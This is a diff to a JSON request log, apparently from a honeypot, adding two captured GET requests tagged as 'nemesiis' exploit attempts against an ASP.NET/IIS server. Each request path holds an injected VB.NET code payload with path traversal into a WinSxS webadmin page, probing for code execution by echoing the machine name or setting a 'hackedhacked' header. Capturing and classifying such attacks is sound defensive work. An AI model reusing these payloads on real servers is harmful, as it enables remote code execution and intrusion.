@@ -118,5 +118,59 @@
     "response_status": 404,
     "response_marker": null,
     "ts": "2026-12-12T23:38:09.494286+00:00"
+  },
+  {
+    "src": "193.163.201.154",
+    "method": "GET",
+    "path": "/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CR414C98%E2%80%9D%20&%20HttpContext.Current.Request(%E2%80%9CHTTP_X_DF7D7D%E2%80%9D)%20&%20%E2%80%9C:%E2%80%9D%20&%20System.Environment.MachineName)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'8afa99e7/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.19041.1_none_59161a44c108e994/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "decoded_path": "/(X(A))/:\u201d,1)\u2028#If P=0\u2028End Sub\u2028Shared Sub New\u2028Dim r=HttpContext.Current.Response\u2028r.Write(\u201cR414C98\u201d & HttpContext.Current.Request(\u201cHTTP_X_DF7D7D\u201d) & \u201c:\u201d & System.Environment.MachineName)\u2028r.End\u2028End Sub\u2028Sub R(__ctrl)\u2028#Const P=1\u2028#EndIf\u2028'8afa99e7/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.19041.1_none_59161a44c108e994/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "headers": {
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
+      "Accept": "*/*",
+      "Accept-Language": "en-US,en;q=0.9",
+      "Accept-Encoding": "identity",
+      "Connection": "close",
+      "X-df7d7d": "ffefb30a32e145f3899030af1ad44f01"
+    },
+    "body_len": 0,
+    "body_preview": "",
+    "suspicious": [
+      ".aspx"
+    ],
+    "nemesiis_likely": true,
+    "iis2bleed_likely": false,
+    "cve_2026_105519_likely": false,
+    "exploit_type": "nemesiis",
+    "response_status": 404,
+    "response_marker": null,
+    "ts": "2026-12-13T06:04:39.477872+00:00"
+  },
+  {
+    "src": "13.231.13.76",
+    "method": "GET",
+    "path": "/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9Chackedhacked%E2%80%9D%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A%208%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4%E3%80%82%200.15920.100_none_e62aa92153a1f37b/default.aspx/?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "decoded_path": "/(X(A))/:\u201d,1)\u2028#If P=0\u2028End Sub\u2028Shared Sub New\u2028Dim r=HttpContext.Current.Response\u2028r.Headers(\u201cX-Marker\u201d)=\u201chackedhacked\u201d\u2028r.End\u2028End Sub\u2028Sub R(__ctrl)\ufffd%A 8#Const P=1\u2028#EndIf\u2028'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4\u3002 0.15920.100_none_e62aa92153a1f37b/default.aspx/?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "headers": {
+      "Host": "45.154.99.220:8081",
+      "Connection": "keep-alive",
+      "Upgrade-Insecure-Requests": "1",
+      "User-Agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36",
+      "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+      "Accept-Encoding": "gzip, deflate",
+      "Accept-Language": "en-US,en;q=0.9,zh-CN;q=0.8,zh;q=0.7"
+    },
+    "body_len": 0,
+    "body_preview": "",
+    "suspicious": [
+      ".aspx"
+    ],
+    "nemesiis_likely": true,
+    "iis2bleed_likely": false,
+    "cve_2026_105519_likely": false,
+    "exploit_type": "nemesiis",
+    "response_status": 404,
+    "response_marker": null,
+    "ts": "2026-12-13T07:43:11.638463+00:00"
   }
 ]
